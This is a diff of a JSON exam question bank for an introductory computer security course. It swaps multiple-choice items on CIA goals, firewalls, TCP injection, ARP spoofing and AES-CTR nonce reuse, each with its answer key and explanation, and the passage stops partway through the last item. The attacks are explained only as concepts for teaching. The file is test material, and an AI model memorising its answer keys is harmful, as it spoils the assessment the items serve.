@@ -1,410 +1,410 @@
 [
  {
-  "id": "goals-021",
+  "id": "goals-024",
   "subject": "goals",
-  "added": "2026-12-27",
-  "question": "A municipality has a public web page that tells citizens which roads are closed and where to go during a flood. Everybody may read it, and no login is needed. How important are the three security goals for the content of this page?",
+  "added": "2026-12-28",
+  "question": "A company locks an account for 24 hours after three wrong passwords. On the morning of an important auction, somebody types three wrong passwords for each of the company's buyers, whose usernames are their email addresses. What has happened?",
   "options": [
-   "Confidentiality is the most important goal, since the page belongs to a public authority.",
-   "Only availability is important, since public information cannot be harmed by changes.",
-   "Integrity and availability are very important, while confidentiality hardly matters.",
-   "None of the goals is important, since the page contains no personal or secret data."
+   "No security goal is broken, since the lock worked and the attacker did not get access.",
+   "The attacker has broken confidentiality, since the lock shows that the usernames exist.",
+   "The measure that protects confidentiality has been used to break availability for the buyers.",
+   "The attacker has broken integrity, since the passwords of the buyers have been changed."
   ],
   "answer": 2,
-  "explanation": "The information is meant for everybody, so there is nothing to keep secret. But false directions (integrity) or a page that is down (availability) during a flood could cost lives.",
-  "details": "The three goals (CIA) must be judged separately for each system:\n- Confidentiality: only authorised people can read the information.\n- Integrity: the information is not changed by unauthorised people.\n- Availability: the information can be used when it is needed.\n\nNow apply them to the page:\n- Everybody is authorised to read it, so reading it breaks no goal. Confidentiality of the content hardly matters.\n- If an attacker changes the directions, people may drive into the flood. Integrity is very important.\n- If the page is down during the flood, for example because of a denial-of-service attack, people do not get the warning. Availability is very important.\n\nWhy the others are wrong:\n- Who owns the page does not decide the goal. What matters is the harm if the goal is broken.\n- That information is public only means that everybody can read it. It does not mean that everybody may change it, and false public information can do great harm.\n- Security is not only about secrets. Two of the three goals are about something else.\n\nExam tip: ask three questions about the scenario. What if someone reads it? What if someone changes it? What if it is gone? In this course the A in CIA is availability. The textbook's crypto chapter uses the third property authenticity instead.",
-  "slides": "L1 intro26 s.40-42",
-  "book": "§5.6 (C and I), §34.1 (availability); Stallings Problem 1.4"
+  "explanation": "The attacker never gets in, but the buyers cannot get in either. The lock is meant to stop password guessing, and it gives anybody who knows a username a simple denial-of-service attack.",
+  "details": "Security goals can pull in different directions. A measure that strengthens one goal can weaken another, so each measure must also be judged by how an adversary could misuse it.\n\nIn this scenario:\n- The lock is meant to protect confidentiality and integrity, because it stops an attacker from guessing passwords.\n- The attacker does not want to guess correctly. Three wrong guesses per account are enough to trigger the lock.\n- The buyers, who are authorised, cannot use the system when they need it. That is a loss of availability, so this is a denial-of-service attack.\n\nA better design slows guessing down without shutting out the owner. Examples are a short delay that grows with each wrong guess, a limit per sender, or a second factor.\n\nWhy the others are wrong:\n- The usernames are email addresses that the attacker already knew, so the lock reveals nothing important.\n- Wrong guesses do not change any password, so integrity is intact.\n- That the attacker stays out only means that confidentiality is kept. Availability is a security goal too.\n\nExam tip: when a scenario describes a protection mechanism, ask what happens if the adversary triggers it on purpose.",
+  "slides": "L1 intro26 s.40-42; L7 aac24 s.14",
+  "book": "§14.5 (rate limiting), §34.1-34.2 (denial of service)"
  },
  {
-  "id": "goals-022",
+  "id": "goals-025",
   "subject": "goals",
-  "added": "2026-12-27",
-  "question": "A customer orders shares through a broker's website after logging in with a password. The price falls, and the customer now claims: 'I never placed that order, your own staff must have made it up.' The broker is sure that the customer is lying, but cannot prove it in court. Which security goal was the system missing?",
+  "added": "2026-12-28",
+  "question": "A manufacturer has put the same hidden administrator password in the software of all its 10,000 network cameras. It is not mentioned in the manual. The manufacturer says: 'This follows Kerckhoffs' principle. The password is a secret key, and only we know it.' What is the best assessment?",
   "options": [
-   "Confidentiality: the order should have been hidden from the broker's own staff.",
-   "Availability: the customer should have been able to cancel the order at any time.",
-   "Non-repudiation: the customer should not be able to deny the order afterwards.",
-   "Authentication: the broker should have known who was logged in to the website."
-  ],
-  "answer": 2,
-  "explanation": "Non-repudiation means that a party cannot later deny what it did, because there is proof that also convinces others. A digital signature from the customer could give this. A login only convinces the broker itself.",
-  "details": "Non-repudiation means that somebody who has done something, such as placing an order, cannot successfully deny it later. The key point is proof that convinces a third party, for example a judge.\n\nIn the scenario:\n- The customer logged in, so the broker itself had good reason to believe who it was.\n- But the only evidence is the broker's own records. The broker could have written them itself.\n- So a judge has one party's word against the other's.\n\nA solution is that the customer signs each order with a private key that only the customer has. Everybody can verify the signature with the public key, but the broker cannot create it. A MAC would not be enough, since the broker would know the same key and could have made the tag.\n\nWhy the others are wrong:\n- Authentication was in place through the password. It lets the broker know who the customer is, but does not give proof to others.\n- Hiding the order from the staff would not prove who made it.\n- Being able to cancel is a business rule, and has nothing to do with who placed the order.\n\nExam tip: authentication answers 'who are you?' now. Non-repudiation answers 'can you deny it later?'. The word appears on the slide with the extended goals, together with accountability, privacy and others.",
-  "slides": "L1 intro26 s.44; L4 asym s.20-21",
-  "book": "§12.1 (signatures); the term non-repudiation is slides only"
- },
- {
-  "id": "goals-023",
-  "subject": "goals",
-  "added": "2026-12-27",
-  "question": "A start-up builds a payroll system as one large program that runs with administrator rights and handles login, salaries and printing. 'We will add the security after the launch,' says the manager. What is the main problem with this plan, according to the security principles in the reading?",
-  "options": [
-   "Security that is added later must be kept secret, which breaks open design.",
-   "The program cannot be patched after the launch, since all of its users depend on it.",
-   "It is hard to divide the finished program into parts with few privileges later on.",
-   "Attackers only look for errors in new systems, so the launch is the riskiest time."
-  ],
-  "answer": 2,
-  "explanation": "This is the principle 'design security in from the start'. When the architecture is fixed, it is hard to introduce least privilege, separation and complete mediation. Patches can fix single errors, but not a bad structure.",
-  "details": "The textbook has the principle 'design security in from the start'. It is usually difficult to add security to a system that has already been designed and implemented, because you are stuck with the architecture that was chosen.\n\nIn the scenario everything is in one program with administrator rights:\n- An error in the printing code gives an attacker the rights to change salaries too. Least privilege is broken.\n- To fix this, the program must be divided into parts that each have only the rights they need. That means changing how all of the code fits together.\n- After the launch there are also customers and old data formats that must keep working. Backwards compatibility can force you to keep the insecure solutions.\n\nIf the parts had been separated from the beginning, it would have been far cheaper.\n\nWhy the others are wrong:\n- Systems can be patched after the launch, and should be. But a patch typically corrects one error, not the structure.\n- Old systems are attacked as well. Many attacks use old and known vulnerabilities in systems that were never updated.\n- Nothing about later additions requires secrecy. Open design applies whenever a mechanism is added.\n\nExam tip: this principle is in the reading but is not on the slides. The slides' eight principles, such as least privilege and complete mediation, are what becomes difficult to add later.",
-  "slides": "L1 intro26 s.47-52 (related); the principle itself is reading only",
-  "book": "§1.11, §1.6"
- },
- {
-  "id": "net-021",
-  "subject": "net",
-  "added": "2026-12-27",
-  "question": "An attacker wants to flood a victim with large answers from other people's servers, by sending requests with the victim's IP address as the source. This works well with DNS over UDP. Why does it not work to request large web pages over TCP in the same way?",
-  "options": [
-   "TCP encrypts the source address, so that the server notices when it has been forged.",
-   "The page is only sent after a handshake, which the attacker cannot complete without seeing the SYN-ACK.",
-   "Routers on the internet check the source address of TCP packets, but not of UDP packets.",
-   "Web pages are smaller than DNS answers, so the attacker would not gain anything."
+   "The manufacturer is right: the principle allows secret keys, and a password works in the same way as a key.",
+   "The manufacturer is wrong: anyone who examines one camera can find the password, and it then opens all of them.",
+   "The manufacturer is wrong: according to the principle, passwords and keys should be public like the design.",
+   "The manufacturer is right, if the password is so long that it cannot be guessed by trying all possibilities."
   ],
   "answer": 1,
-  "explanation": "With UDP a single packet with a forged source is enough to trigger the answer. With TCP the server first sends a SYN-ACK to the victim. The attacker does not see its sequence number and cannot finish the handshake, so no page is sent.",
-  "details": "A reflection attack sends requests with a forged source address, so that the answers go to the victim. If the answers are larger than the requests, it is also an amplification attack.\n\nWith UDP there is no connection:\n- The attacker sends one DNS request with the victim's address as the source.\n- The server answers at once, and the large answer goes to the victim.\n\nWith TCP there is a three-way handshake first:\n- The attacker sends a SYN with the victim's address as the source.\n- The server sends its SYN-ACK, with a random sequence number, to the victim.\n- The attacker does not see it, and therefore cannot send the correct ACK.\n- The connection is never established, so the attacker cannot ask for the page.\n\nThe victim only gets small SYN-ACK packets, not the large page.\n\nWhy the others are wrong:\n- TCP encrypts nothing. The source address is in the IP header, and it can be forged for TCP and UDP alike.\n- Web pages are often much larger than DNS answers. Size is not the obstacle.\n- Ingress filtering (RFC 2827) looks at the IP address, whatever protocol is on top.\n\nExam tip: IP spoofing is blind, since the answers go to somebody else. It therefore fits attacks where one packet is enough, such as UDP reflection and SYN floods.",
-  "slides": "L2 netsec s.43, s.48, s.62-67",
-  "book": "§30.3-30.4, §30.7; amplification is slides only"
+  "explanation": "A secret that is built into every copy of a product is part of the mechanism, not a key. The adversary can buy a camera and take it apart. A real key is different for each user and can be replaced.",
+  "details": "The principle of open design (Kerckhoffs' principle) says that security should not depend on the secrecy of the mechanism. Only the key may be secret. We must assume that the adversary knows the system.\n\nWhat makes something a key?\n- It is chosen separately for each user or device.\n- It can be replaced quickly if it leaks.\n- The adversary does not get it together with the product.\n\nThe hidden password fails on all three points. The adversary can buy one camera, read its software and find the password. After that, all 10,000 cameras are open, and the password can only be changed by updating the software of every one. The password is therefore a part of the design, and the design cannot be kept secret.\n\nWhy the others are wrong:\n- Calling the password a key does not make it one. What matters is how it is chosen, stored and replaced.\n- A long password protects against guessing. Here the attacker reads it and does not have to guess.\n- The principle does not say that keys should be public. It says that everything except the key may be public.\n\nExam tip: look for secrets that are 'baked into' a product. They are security through obscurity, even when they are called keys or passwords.",
+  "slides": "L1 intro26 s.48",
+  "book": "§1.9 (Shannon's maxim), §5.8 (Kerckhoffs' principle)"
  },
  {
-  "id": "net-022",
-  "subject": "net",
-  "added": "2026-12-27",
-  "question": "A small museum is mentioned on national television. Within a minute 80,000 ordinary people open its website, and the server stops responding. Which statement is correct?",
+  "id": "goals-026",
+  "subject": "goals",
+  "added": "2026-12-28",
+  "question": "A shipyard that builds naval ships discovers that intruders have been in its network for 14 months. They used two vulnerabilities that were unknown until then. They have copied drawings, but have not demanded money, destroyed anything or told anyone. Which type of adversary is the most likely, and why?",
   "options": [
-   "No security goal is affected, since availability is only about attacks by an adversary.",
-   "Availability is lost although nobody attacks, and a filter cannot separate good visitors from bad.",
-   "Ingress filtering at the internet providers would have stopped most of these requests.",
-   "It is a reflection attack, and the firewall should block replies to requests that were never sent."
+   "Activists, since the target builds ships for the navy, and many people disagree with that.",
+   "Vandals, since the intruders have no visible motive and did not demand anything for the data.",
+   "A state, since the intruders have large resources and patience, and want secret information.",
+   "Criminals, since only they use unknown vulnerabilities, which can be sold for a lot of money."
   ],
-  "answer": 1,
-  "explanation": "This is the Slashdot effect: a flood of legitimate visitors. It is one reason why denial of service cannot be prevented completely. Defences that look for forged or unwanted packets do not help, since every request is genuine.",
-  "details": "Availability means that a system can be used when it is needed. The slides use the name 'the Slashdot effect' for a website that is overwhelmed by ordinary visitors, because a popular site has linked to it.\n\nLook at the requests in the scenario:\n- They have real source addresses.\n- They complete the TCP handshake.\n- They ask for normal pages, once or a few times each.\n\nSo there is nothing wrong with any single request. A clever attacker with a large botnet can send traffic that looks almost the same. That is why the slides say that denial of service cannot be prevented completely. What helps is more capacity, simpler pages that cost the server less, or copies of the site on several servers.\n\nWhy the others are wrong:\n- The site is down for its visitors, so availability is lost. The cause does not have to be an adversary.\n- In a reflection attack the victim receives answers to requests that it never sent. Here it receives real requests.\n- Ingress filtering (RFC 2827) removes packets with a forged source address. These addresses are not forged.\n\nExam tip: match each defence with what it recognises. Ingress filtering finds forged addresses, SYN cookies save memory for half-open connections, and CAPTCHAs find machines. None of them removes real people.",
-  "slides": "L2 netsec s.59-60, s.69-70",
-  "book": "§34.1-34.2, §34.4"
+  "answer": 2,
+  "explanation": "Unknown vulnerabilities, 14 months of silence and an interest in military drawings point to espionage by a state. Criminals normally want money, activists want attention, and vandals want to make visible trouble.",
+  "details": "The lecture divides adversaries into four types: vandals, activists, criminals and states. They differ in motive, resources and patience. Knowing the most likely adversary is part of the threat model, since it tells you what you must protect against.\n\nCompare the clues with each type:\n- Motive: secret drawings of naval ships are valuable for another country's defence.\n- Resources: two vulnerabilities that nobody else knows are expensive to find or buy.\n- Patience: the intruders stayed for 14 months and avoided being noticed.\n\nAll three fit a state that carries out espionage. The Danish threat assessment for 2025 rates cyber espionage as VERY HIGH and mentions information about defence.\n\nWhy the others are wrong:\n- Criminals may use unknown vulnerabilities, but they are not the only ones. They want money, so one would expect ransom, fraud or a sale.\n- Activists may well dislike the shipyard, but they want attention and would publish the attack.\n- Vandals want to destroy or show off. Silent copying for 14 months is the opposite.\n\nThis is a conclusion about what is most likely, and not a proof. Criminals can also sell to a state.\n\nExam tip: use motive, resources and visibility to tell the four types apart.",
+  "slides": "L1 intro26 s.23-27, s.32",
+  "book": "§1.1 (know your threat model)"
  },
  {
-  "id": "net-023",
+  "id": "net-024",
   "subject": "net",
-  "added": "2026-12-27",
-  "question": "A firewall goes through its rules from the top, and the first rule that matches a packet decides:\n\n1. drop tcp *:* -> 10.0.0.5:*\n2. allow tcp *:* -> 10.0.0.5:443\n3. drop * *:* -> *:*\n\n10.0.0.5 is the company's web server. What happens when a customer on the internet opens an HTTPS connection to it, and what should be done?",
+  "added": "2026-12-28",
+  "question": "A company's firewall blocks all connections from the internet to the internal network. An employee takes a laptop on a trip, and it is infected with malware on a hotel network. Back at the office the laptop is connected to the internal network, and the malware attacks the other computers. Why does the firewall not stop it?",
   "options": [
-   "The connection is dropped by rule 1, so rule 2 should be placed before rule 1.",
-   "The connection is allowed, since rule 2 is more specific than the other two rules.",
-   "The connection is dropped by rule 3, so rule 3 should be removed from the list.",
-   "The connection is first allowed by rule 2 and then dropped by rule 3, so they should be swapped."
+   "The firewall only sees traffic between the internal network and the internet, and this attack stays inside.",
+   "The firewall only checks the first packet of each connection, and the malware arrives in a later packet.",
+   "The firewall cannot read the malware's packets, since the traffic on an internal network is encrypted.",
+   "The laptop has already opened a connection from the hotel, so the firewall treats its traffic as a reply."
   ],
   "answer": 0,
-  "explanation": "HTTPS uses TCP port 443. Rule 1 matches all TCP to 10.0.0.5, including port 443, so the firewall never gets to rule 2. The last rule is a sensible default-deny and should stay.",
-  "details": "A packet filter has a list of rules. The textbook describes that the rules are examined one by one, and that the first matching rule decides. The sign * means 'anything'.\n\nFollow the customer's packet, which is TCP to 10.0.0.5, port 443:\n- Rule 1: TCP? Yes. To 10.0.0.5? Yes. Any port? Yes, port 443 is included. It matches, and the packet is dropped.\n- Rules 2 and 3 are never examined.\n\nIf rule 2 is moved to the top, port 443 is allowed, and all other TCP to the server is dropped by the next rule. In fact rule 1 is then not needed, since the last rule drops everything that has not been allowed.\n\nWhy the others are wrong:\n- This firewall uses the order, not how specific a rule is.\n- Rule 3 is not the cause. It is the default-deny rule, and it is an example of fail-safe defaults. Without it, the firewall's behaviour for all other traffic is no longer defined by the list.\n- A packet is decided by one rule only. It does not continue after a match.\n\nExam tip: always go through the list from the top and stop at the first match. With default-deny, a forgotten rule means that something does not work, and somebody complains. With default-allow, a forgotten rule is a hole that nobody notices.",
-  "slides": "L2 netsec s.69 (firewalls); L1 intro26 s.51; mainly reading",
-  "book": "§35.2-35.3"
+  "explanation": "A firewall works at the border between two networks. When the infected laptop is carried past it, the attack comes from inside and never passes the firewall. This is why you also need protection on the computers themselves.",
+  "details": "A firewall enforces a policy at a choke point: a place that all traffic between the internal network and the internet must pass. This is efficient, since one device can protect thousands of machines. But it can only decide about traffic that actually passes through it.\n\nWhat happens here:\n- In the hotel, the laptop is outside the company's firewall and has no protection from it.\n- At the office, the employee carries the laptop through the door. The malware does not cross the firewall.\n- The traffic from the laptop to the other computers stays on the internal network, so the firewall never sees it.\n\nThe textbook describes such networks as having a 'crunchy outer coating, with a soft, chewy center'. Defence in depth helps: a firewall on each computer, patching, and a network divided into parts.\n\nWhy the others are wrong:\n- A stateful firewall checks every packet that passes it and not only the first one. But here nothing passes.\n- State about a connection in the hotel does not exist in the company's firewall, which was not involved.\n- Traffic on an internal network is often not encrypted, and the firewall would not see it in any case.\n\nExam tip: ask which way the packets travel. A firewall can only filter what goes through it.",
+  "slides": "L2 netsec s.69 (firewalls); L1 intro26 s.53; mainly reading",
+  "book": "§35.5 (security perimeter), §35.7 (malicious insider problem)"
  },
  {
-  "id": "sym-021",
-  "subject": "sym",
-  "added": "2026-12-27",
-  "question": "A program encrypts messages with AES in CBC mode, but always uses the same IV and the same key. Eve sees the ciphertexts of two different messages of three blocks each. The first two blocks of the messages are identical, and the third block is different. What can Eve learn from the ciphertexts?",
+  "id": "net-025",
+  "subject": "net",
+  "added": "2026-12-28",
+  "question": "Alice has an unencrypted TCP connection to a server. Mallory can see all the packets, but cannot stop or change them. The server expects the byte with sequence number 5000 next. Before Alice sends anything, Mallory sends a packet with Alice's IP address, the right ports, sequence number 5000 and 100 bytes of false data. What does the server do?",
   "options": [
-   "The content of the first block, since Eve can remove the IV that she knows.",
-   "The XOR of the two messages, just as when the key of a one-time pad is reused.",
-   "Nothing, since the chaining in CBC hides all equalities between two messages.",
-   "That the messages begin with the same two blocks, but not what the blocks contain."
+   "It rejects the false data, since the packet comes from another MAC address than Alice's packets.",
+   "It rejects the false data, since the TCP checksum shows that the packet does not come from Alice.",
+   "It keeps both packets, and asks Alice which of them is the right one before it uses the data.",
+   "It accepts the false data, and treats Alice's next packet as data that it has already received."
   ],
   "answer": 3,
-  "explanation": "With the same key and IV, CBC is deterministic: equal beginnings give equal ciphertext blocks, up to the first difference. In CTR mode, a reused IV would be much worse, since it reveals the XOR of the messages.",
-  "details": "In CBC mode each plaintext block is XORed with the previous ciphertext block before it is encrypted: C_i = E_k(P_i XOR C_(i-1)). For the first block the IV is used instead, so C_1 = E_k(P_1 XOR IV).\n\nCompare the two messages:\n- Block 1: same P_1, same IV and same key, so C_1 is the same.\n- Block 2: same P_2 and same C_1, so C_2 is the same.\n- Block 3: P_3 is different, so the input to AES is different, and C_3 is different.\n\nEve sees two equal ciphertext blocks and then a different one. This tells her how far the messages are alike. If they had continued after the difference, all later blocks would have been different too, because of the chaining.\n\nWhy the others are wrong:\n- The XOR of the messages leaks when the IV is reused in CTR mode, since the same key stream is used twice.\n- Chaining hides equal blocks inside one message. Only a new IV for each message hides equal beginnings.\n- Knowing the IV does not help. It is normally sent in the clear, and P_1 XOR IV is still protected by AES.\n\nExam tip: the IV does not have to be secret, but it must be new and, for CBC, random and unpredictable. Remember the difference: a reused IV in CBC leaks a common beginning, while in CTR it is a catastrophe.",
-  "slides": "L3 lecture3 s.32-33",
-  "book": "§6.6, §6.9"
+  "explanation": "TCP recognises a packet by addresses, ports and sequence numbers, and Mallory can see all of them. The first packet with the expected number wins. Alice's real data with the same numbers looks like a repeated packet.",
+  "details": "TCP numbers the bytes in a connection, so that the receiver can put them in the right order and throw away duplicates. The numbers were made for accidental errors, such as lost or repeated packets. They do not prove who sent the data.\n\nStep by step:\n- Mallory is on-path: she can read the packets, but not stop them. So she knows the addresses, the ports and the next sequence number.\n- Her packet fits the connection perfectly. The server accepts the 100 bytes and now expects number 5100.\n- When Alice sends her real data from number 5000, the server has already received these numbers, and treats the bytes as a repetition.\n\nMallory only has to be faster than Alice. An attacker who can also block packets does not even need to win this race.\n\nWhy the others are wrong:\n- The MAC address is only used on the local link. It is replaced at each router, and the server does not compare it.\n- TCP has no mechanism for asking the sender which packet is genuine.\n- The checksum finds transmission errors. It uses no key, so Mallory can compute a correct one.\n\nExam tip: random sequence numbers help against an attacker who cannot see the traffic. Against one who can, you need cryptography, such as TLS.",
+  "slides": "L2 netsec s.47-52",
+  "book": "§30.6 (packet injection), §30.7"
  },
  {
-  "id": "sym-022",
-  "subject": "sym",
-  "added": "2026-12-27",
-  "question": "An attacker has a machine that can try all keys of a cipher with 40-bit keys in one hour. How long does the same machine need to try all keys of a cipher with 56-bit keys, if testing one key takes equally long?",
+  "id": "net-026",
+  "subject": "net",
+  "added": "2026-12-28",
+  "question": "A small company has six computers on one local network. It fears that an attacker on this network will use ARP spoofing to get the traffic between the computers and the router. Which measure prevents the forged ARP replies from having this effect?",
   "options": [
-   "About 1.4 hours, since the key is 1.4 times as long.",
-   "About 65,000 hours, which is more than seven years.",
-   "About 256 hours, which is between ten and eleven days.",
-   "About 16 hours, since the key has 16 more bits."
-  ],
-  "answer": 1,
-  "explanation": "Each extra bit doubles the number of keys. 16 extra bits give 2^16 = 65,536 times as many keys, so it takes 65,536 hours, or about 7.5 years.",
-  "details": "In a brute-force attack the attacker tries every possible key. A key of n bits has 2^n possible values, so the time is proportional to 2^n and not to n.\n\nThe calculation:\n- 40 bits: 2^40 keys take 1 hour.\n- 56 bits: 2^56 keys.\n- The ratio is 2^56 / 2^40 = 2^(56-40) = 2^16 = 65,536.\n- The time is therefore 65,536 hours. Divided by 24 it is about 2,731 days, or about 7.5 years.\n\nOn average the attacker finds the key after half of this time. With 128-bit keys the ratio would be 2^88, which is far beyond any machine.\n\nWhy the others are wrong:\n- 1.4 is the ratio between the key lengths (56/40). But the number of keys grows exponentially with the length.\n- 16 hours would be right if every extra bit added one hour. In fact every extra bit doubles the time.\n- 256 is 2^8, which corresponds to 8 extra bits and not 16.\n\nNote that 56 bits was the key length of DES, and that it is too short today, since an attacker can use many fast machines at the same time. AES uses at least 128 bits.\n\nExam tip: subtract the key lengths and calculate 2 to that power. And remember that a long key is not enough on its own: the substitution cipher has 26! keys, but it is broken by frequency analysis.",
-  "slides": "L3 lecture3 s.7, s.11-14, s.22",
-  "book": "§6.4, §10.5 (security levels)"
- },
- {
-  "id": "sym-023",
-  "subject": "sym",
-  "added": "2026-12-27",
-  "question": "An alarm system sends the text OK or ALARM every hour. The text is padded to a fixed length and encrypted with AES-CTR and a new nonce each time. The system also sends the tag HMAC(k2, m), where m is the text before encryption, and k2 is a separate key. Eve sees everything that is sent. What can she find out?",
-  "options": [
-   "Nothing at all, since both the encryption and the HMAC are secure on their own.",
-   "The key k2, since she can guess the text and then solve the equation for the key.",
-   "When the text changes, since the same text always gives the same tag.",
-   "How to forge an ALARM message, since the tag is not covered by the encryption."
-  ],
-  "answer": 2,
-  "explanation": "HMAC is deterministic: the same text and key give the same tag. So the tags reveal when the status changes, although the encryption hides it. With encrypt-then-MAC the tag is computed over the ciphertext, which is new each time.",
-  "details": "A MAC protects integrity and authenticity. It does not promise confidentiality. HMAC has no random value in it, so the same key and the same text always give the same tag.\n\nWhat Eve sees hour after hour:\n- The ciphertext is different each time, because the nonce is new.\n- The tag is the same, as long as the text is OK.\n- One night the tag is different. Eve concludes that the text is now ALARM.\n\nShe cannot calculate the text from the tag, but she does not need to. That the tag changes is enough.\n\nThe solution is encrypt-then-MAC: the tag is computed over the nonce and the ciphertext. They are new each time, and so is the tag. An AEAD scheme such as AES-GCM also solves the problem.\n\nWhy the others are wrong:\n- Two secure building blocks can be combined in an insecure way. That is the point of the question.\n- Even if Eve knows the text and its tag, she cannot find the key of a secure MAC.\n- To make a tag for a text that she has not seen tagged, Eve needs k2. That the tag is sent in the clear is normal and does not make it possible to forge.\n\nExam tip: ask what the tag is computed over. If it is the plaintext and the tag is sent openly, equal messages can be seen. The system also has no protection against replay, since the text contains no time or number.",
-  "slides": "L3 lecture3 s.44-50",
-  "book": "§8.6-8.7"
- },
- {
-  "id": "asym-021",
-  "subject": "asym",
-  "added": "2026-12-27",
-  "question": "Consider the group Z*_11 = {1, 2, ..., 10} with multiplication modulo 11. The element 2 is a generator of the group. What is 2^104 mod 11?",
-  "options": [
-   "5, since the exponent can be reduced modulo 10, so that 2^104 = 2^4.",
-   "10, since the exponent can be reduced modulo 11, so that 2^104 = 2^5.",
-   "It cannot be found in practice, since this is the discrete logarithm problem.",
-   "1, since every large power of a generator gives the identity of the group."
+   "Enter the router's MAC address as a fixed entry in each computer's ARP table, and each computer's in the router's.",
+   "Set up a firewall between the router and the internet that blocks all ARP replies that come from outside.",
+   "Use a longer checksum in the Ethernet frames, so that the computers can recognise the forged replies.",
+   "Let a DHCP server give the computers new IP addresses each morning, so that old ARP entries become invalid."
   ],
   "answer": 0,
-  "explanation": "The group has 10 elements, so 2^10 = 1. Therefore 2^104 = (2^10)^10 · 2^4 = 2^4 = 16 = 5 modulo 11. Exponents are reduced modulo the order of the group, not modulo p.",
-  "details": "The order of a group is the number of its elements. Z*_p has the elements 1 to p - 1, so its order is p - 1. For Z*_11 the order is 10.\n\nThe slides state that g^q = 1 for every element g in a group of order q. So the powers repeat with a period of 10:\n- 2^10 = 1 modulo 11\n- 2^104 = 2^(10·10 + 4) = (2^10)^10 · 2^4 = 1 · 2^4\n- 2^4 = 16, and 16 - 11 = 5\n\nCheck that 2^10 = 1: 2^5 = 32, which is 10 modulo 11, that is -1. Then 2^10 = (-1)^2 = 1.\n\nWhy the others are wrong:\n- Numbers in the group are reduced modulo 11, but exponents are reduced modulo the order, 10. This is the classic mistake.\n- Only exponents that are multiples of 10 give 1 for a generator. The size of the exponent does not matter.\n- The discrete logarithm goes the other way: given 2^x, find x. To calculate a power is easy, even with very large exponents.\n\nExam tip: for g^x mod p, first reduce x modulo p - 1, and then calculate. The slides call g^q = 1 'Fermat's little theorem'. Strictly speaking that is the name for the case Z*_p, and the general rule for finite groups is Lagrange's theorem.",
-  "slides": "L4 asym s.10-11",
-  "book": "§12.3 (Euler's theorem); otherwise slides only"
+  "explanation": "ARP spoofing works because a computer believes any reply and updates its table. Fixed (static) entries are not changed by replies. This is realistic in a very small network, but hard to maintain in a large one.",
+  "details": "ARP finds the MAC address that belongs to an IP address on the local network. A computer asks everybody, 'Who has this IP address?', and saves the reply in its ARP table. There is no check of who replies, so an attacker can send a false reply and link the router's IP address to the attacker's own MAC address.\n\nA static entry is written by the administrator and is not changed by ARP replies. The computers then always use the router's real MAC address. The router needs entries for the computers too, since the attacker could otherwise redirect the traffic in the other direction.\n\nThe assigned paper by Riser mentions this solution and its limit: in a large network that changes often, it is impossible to keep all the entries updated. There, one can bind MAC addresses in the switch, or use a tool such as arpwatch, which gives an alarm when an entry changes.\n\nWhy the others are wrong:\n- ARP is only used on the local network. The attacker is inside, so a firewall towards the internet sees nothing.\n- New IP addresses only make the computers ask again, and the attacker can answer again.\n- A checksum finds accidental errors. The attacker can compute a correct one for a false reply.\n\nExam tip: encryption such as TLS does not stop ARP spoofing, but it limits what the attacker gains.",
+  "slides": "L2 netsec s.38, s.42; Riser p.3-4 (ARP spoofing)",
+  "book": "§26.3-26.5"
  },
  {
-  "id": "asym-022",
-  "subject": "asym",
-  "added": "2026-12-27",
-  "question": "In a Diffie-Hellman exchange with a very large prime p, Alice chooses a random secret number a of 256 bits and computes g^a mod p. Eve sees g, p and g^a mod p. Why can Alice compute the power in a moment, while Eve cannot find a?",
+  "id": "sym-024",
+  "subject": "sym",
+  "added": "2026-12-28",
+  "question": "A sensor encrypts its messages with AES in CTR mode. The nonce is a number that starts at 0 and goes up by one for each message, but after a power cut it starts at 0 again. The key is never changed. Eve sees the ciphertext c1 of the first message before a power cut, and the ciphertext c2 of the first message after it. She also knows the plaintext m1. What can she compute?",
   "options": [
-   "Alice and Eve do the same work, but Eve does not know which generator Alice has used.",
-   "Alice uses the private key of the group, which makes it possible to skip most of the steps.",
-   "Alice needs only about 500 multiplications by squaring repeatedly, but no fast way back is known.",
-   "Alice needs about 2^256 multiplications as well, but she can do them before the exchange."
+   "The message m2, since m2 = c1 XOR c2 XOR m1 when the two messages have used the same nonce.",
+   "The AES key, since she knows both the plaintext m1 and the ciphertext c1 that belongs to it.",
+   "Nothing about m2, since the nonce does not have to be secret in CTR mode.",
+   "Only whether m1 and m2 are identical, since AES itself has not been broken."
   ],
-  "answer": 2,
-  "explanation": "With repeated squaring, the number of steps depends on the length of a in bits, so at most about 2 · 256 = 512 multiplications. Finding a from g^a is the discrete logarithm problem, which is believed to be hard. This makes the power a one-way function.",
-  "details": "A one-way function is easy to compute, but practically impossible to reverse. The textbook's example is f(x) = g^x mod p.\n\nThe easy direction uses repeated squaring:\n- Compute g^2, g^4, g^8 and so on, by squaring the previous number. For 256 bits this takes about 255 squarings.\n- Multiply the powers that are needed. For example g^13 = g^8 · g^4 · g^1, since 13 = 8 + 4 + 1.\n- That is at most about 255 more multiplications, so around 500 in total.\n\nThe other direction is the discrete logarithm problem: given g and g^a, find a. Trying all values takes up to 2^256 attempts. There are smarter methods, but none of them is fast enough when p is large and well chosen.\n\nWhy the others are wrong:\n- Multiplying by g one time after another would take about 2^256 steps, and Alice could never finish. The trick is the squaring.\n- A group has no private key. Alice's only secret is a, and it does not give her a shortcut.\n- The generator g is public, and Eve knows it.\n\nExam tip: be precise about what is hard. Eve has to find a (DL), or find g^(ab) directly from g^a and g^b (CDH). That these are hard is an assumption, and it has not been proven.",
-  "slides": "L4 asym s.7, s.14-15",
-  "book": "§10.2-10.3"
+  "answer": 0,
+  "explanation": "The same key and nonce give the same keystream. Eve finds the keystream as c1 XOR m1 and uses it to decrypt c2. This is the same mistake as using a one-time pad twice.",
+  "details": "CTR mode turns a block cipher into a stream cipher. AES encrypts the nonce and a block counter, and the result is a keystream. The message is then XORed with this keystream: c = m XOR keystream. The keystream depends only on the key and the nonce.\n\nAfter the power cut, both are the same as before, so the keystream is repeated:\n- c1 = m1 XOR ks\n- c2 = m2 XOR ks\n- c1 XOR c2 = m1 XOR m2, since the keystream cancels out.\n- Eve knows m1, so c1 XOR c2 XOR m1 = m2 (as far as the shorter message reaches).\n\nEve never touches AES or the key.\n\nWhy the others are wrong:\n- That Eve only sees whether messages are equal would fit a mode where equal input gives equal output. In CTR the leak is much larger. In CBC, a repeated IV reveals only whether the messages begin alike.\n- Knowing a plaintext and its ciphertext does not reveal an AES key. AES is made to resist exactly this.\n- It is true that the nonce may be public. But it must never be used twice with the same key.\n\nA solution is to save the counter in permanent memory, or to change the key after each restart.\n\nExam tip: secret and unique are two different requirements. A nonce needs only the second one.",
